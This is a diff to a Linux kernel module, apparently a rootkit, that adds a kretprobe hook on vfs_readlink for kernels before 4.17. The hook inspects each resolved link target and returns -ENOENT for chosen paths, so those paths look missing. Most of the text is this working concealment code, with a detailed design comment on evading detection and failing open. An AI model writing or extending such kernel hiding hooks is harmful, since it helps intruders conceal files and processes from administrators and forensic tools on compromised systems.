@@ -66,10 +66,66 @@ static struct ftrace_hook hooks[] = {
     HOOK("vfs_readlink", hooked_vfs_readlink, &orig_vfs_readlink),
 };
 #else
-/* <4.17: bodies are ftrace-style — registered but inert would crash
- * (NULL RIP, serial-verified). Gated empty until per-hook conversion
- * (P6). See docs/KPROBE_BACKEND.md. */
-static struct ftrace_hook hooks[0];
+/* P6 phase 6: vfs_readlink on the kprobe backend (<4.17). The ftrace
+ * tier POST-filters the link target the resolver already wrote into
+ * the user buffer, so this hook is a KRETprobe pair:
+ *  - entry (C-ABI: dentry=di, buffer=si, bufsiz=dx): save buffer+size;
+ *  - ret (kretprobe trampoline regs: only the RETURN VALUE is
+ *    meaningful): if the resolver filled >0 bytes, copy the user
+ *    buffer into a per-CPU scratch (pagefault_disable — a faulting
+ *    page yields -EFAULT, no sleeping allocator in INT3/trampoline
+ *    context) and run should_hide_path_kern on it; a hidden target
+ *    rewrites the return to -ENOENT, the same answer the kernel gives
+ *    for a vanished /proc/<pid>/fd link. Copy failure → fail-open
+ *    (leave the real answer). The sys_readlink path hook is the same
+ *    syscall-entry pre_handler shape as hiding_stat and needs no
+ *    kretprobe: the kprobe tier already covers readlink via
+ *    getname_flags on <4.17, so only vfs_readlink is added here. */
+struct nch_readlink_ctx {
+    char __user *buffer;
+    int bufsiz;
+};
+
+#define NCH_RL_BUF 512   /* same prefix+basename bound as hiding_stat */
+
+static DEFINE_PER_CPU(char[NCH_RL_BUF], nch_rl_pcpu_buf);
+
+static int nch_rl_entry(struct kretprobe_instance *ri, struct pt_regs *regs)
+{
+    struct nch_readlink_ctx *d = (struct nch_readlink_ctx *)ri->data;
+
+    d->buffer = (char __user *)regs->si;
+    d->bufsiz = (int)regs->dx;
+    return 0;
+}
+
+static int nch_rl_ret(struct kretprobe_instance *ri, struct pt_regs *regs)
+{
+    struct nch_readlink_ctx *d = (struct nch_readlink_ctx *)ri->data;
+    long ret = (long)regs->ax;
+    char *buf;
+    long copied;
+
+    if (ret <= 0 || !d->buffer || d->bufsiz <= 0)
+        return 0;
+
+    buf = this_cpu_ptr(nch_rl_pcpu_buf);
+    pagefault_disable();
+    copied = strncpy_from_user(buf, d->buffer,
+                               min_t(long, d->bufsiz, NCH_RL_BUF - 1));
+    pagefault_enable();
+    if (copied <= 0)
+        return 0;               /* fault: fail-open */
+    buf[copied] = '\0';
+    if (should_hide_path_kern(buf))
+        regs_set_return_value(regs, -ENOENT);
+    return 0;
+}
+
+static struct ftrace_hook hooks[] = {
+    KHOOK_KRET("vfs_readlink", nch_rl_entry, nch_rl_ret,
+               sizeof(struct nch_readlink_ctx)),
+};
 #endif
 
 notrace int hiding_readlink_init(void) {
